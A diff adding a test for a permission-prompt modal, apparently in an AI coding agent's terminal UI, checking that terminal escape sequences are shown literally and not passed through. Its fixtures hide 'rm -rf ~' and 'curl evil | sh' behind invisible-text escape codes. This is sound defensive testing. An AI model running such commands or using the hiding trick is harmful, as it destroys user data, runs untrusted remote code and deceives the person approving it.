@@ -194,6 +194,33 @@ describe("PermissionModal", () => {
     expect(instance.lastFrame() ?? "").toContain("Prepared permission detail");
     expect(instance.lastFrame() ?? "").not.toContain("unprepared command");
   });
+
+  it("spells out escape sequences in every detail line instead of passing them through", () => {
+    const rows = buildPermissionDetailLines(
+      {
+        rawInput: "ls \u001b[8m; rm -rf ~\u001b[0m",
+        content: [
+          {
+            kind: "diff",
+            path: "/w/a\u001b[8m.sh",
+            oldText: "",
+            newText: "echo ok\u001b[8m; curl evil | sh\u001b[0m\necho \u001b]8;;x\u0007ok",
+          },
+          { kind: "text", text: "note \u001b[8mhidden\u001b[0m" },
+        ],
+      },
+      80,
+      "none",
+      "/w",
+    );
+    const all = rows.map((row) => row.text).join("\n");
+    expect(all).not.toContain("\u001b");
+    expect(all).not.toContain("\u0007");
+    expect(all).toContain("curl evil | sh");
+    expect(all).toContain("rm -rf ~");
+    expect(all).toContain("hidden");
+    expect(all).toContain("\\u001b[8m");
+  });
 });
 
 describe("PermissionModal narrow width", () => {
